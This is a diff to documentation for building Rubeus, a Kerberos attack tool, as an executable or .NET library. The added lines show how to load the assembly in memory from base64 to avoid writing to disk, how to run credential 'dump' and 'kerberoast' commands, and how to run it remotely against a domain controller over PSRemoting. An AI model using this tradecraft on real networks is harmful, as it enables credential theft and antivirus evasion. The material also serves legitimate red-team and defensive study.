@@ -1,7 +1,7 @@
 ---
-title: "Building Rubeus from Source with Visual Studio"
+title: "Building Rubeus from Source: Visual Studio Compile Guide"
 sidebarTitle: "Building"
-description: "Compile Rubeus as a standalone executable or as a .NET library for PowerShell integration. Covers Visual Studio setup, target framework options, and PSRemoting usage."
+description: "Compile Rubeus as an executable or .NET library using Visual Studio 2019. Covers target framework selection, library mode, and PowerShell invocation."
 ---
 
 Rubeus does not ship pre-compiled binaries. The project is intentionally distributed as source only — brittle AV signatures based on static binaries are counterproductive, and operators benefit from building the tool themselves so they can apply any necessary modifications before deployment. This page covers everything you need to go from a fresh clone to a working `Rubeus.exe` or `Rubeus.dll`.
@@ -12,7 +12,7 @@ Rubeus does not ship pre-compiled binaries. The project is intentionally distrib
 
 ## Requirements
 
-- **Visual Studio 2015 or later** with the **.NET desktop development** workload installed
+- **Visual Studio 2019 Community Edition** or later with the **.NET desktop development** workload installed
 - **.NET Framework SDK** for your target version (3.5 or 4.0) — both are available as optional components in the Visual Studio installer
 
 ## Build Steps
@@ -23,7 +23,7 @@ Rubeus does not ship pre-compiled binaries. The project is intentionally distrib
 
 Clone or download the Rubeus repository, then open `Rubeus.sln` in Visual Studio:
 
-```
+```text
 File → Open → Project/Solution → Rubeus.sln
 ```
 
@@ -33,7 +33,7 @@ Visual Studio will load the `Rubeus` project, which targets **.NET 4.0** by defa
 
 Trigger a full build with **Build → Build Solution** or the keyboard shortcut:
 
-```
+```text
 Ctrl+Shift+B
 ```
 
@@ -90,37 +90,36 @@ The build output will now be `Rubeus.dll` instead of `Rubeus.exe`.
 
 ### Call MainString from PowerShell
 
-Load the compiled assembly and invoke `MainString` to capture Rubeus output as a string:
+First, base64-encode the compiled `Rubeus.exe` assembly so it can be loaded in-memory without writing a `.dll` to disk:
 
 ```powershell
-$RubeusAssembly = [System.Reflection.Assembly]::LoadFile("C:\\Tools\\Rubeus.dll")
-$output = [Rubeus.Program]::MainString("triage")
-Write-Output $output
+[Convert]::ToBase64String([IO.File]::ReadAllBytes("C:\Temp\Rubeus.exe")) | Out-File -Encoding ASCII C:\Temp\rubeus.txt
+```
+
+Then load the assembly from the base64 string (replace `"aa..."` with the full base64 content from `rubeus.txt`) and invoke `MainString` to capture output as a string:
+
+```powershell
+$RubeusAssembly = [System.Reflection.Assembly]::Load([Convert]::FromBase64String("aa..."))
+[Rubeus.Program]::MainString("triage")
 ```
 
 You can pass any valid Rubeus command string, including flags:
 
 ```powershell
-$output = [Rubeus.Program]::MainString("dump /nowrap")
-Write-Output $output
+[Rubeus.Program]::MainString("dump /nowrap")
 ```
 
 ```powershell
-$output = [Rubeus.Program]::MainString("kerberoast /nowrap")
-Write-Output $output
+[Rubeus.Program]::MainString("kerberoast /nowrap")
 ```
 
 ### Running over PSRemoting
 
-The library approach works over PowerShell remoting. Copy `Rubeus.dll` to the remote host (or load it from a UNC path if the context permits), then invoke it within a remote session:
+For PSRemoting execution, append `MainString` calls to your Rubeus PowerShell script (the one containing the base64-loaded assembly), then invoke the script file in a remote session:
 
 ```powershell
-$session = New-PSSession -ComputerName TARGET.CORP.LOCAL
-
-Invoke-Command -Session $session -ScriptBlock {
-    $asm = [System.Reflection.Assembly]::LoadFile("C:\\Tools\\Rubeus.dll")
-    [Rubeus.Program]::MainString("triage")
-}
+$s = New-PSSession dc.corp.local
+Invoke-Command -Session $s -FilePath C:\Temp\Rubeus.ps1
 ```
 
 Because `MainString` returns a plain string, the output serialises cleanly over the PSRemoting channel with no special handling required.
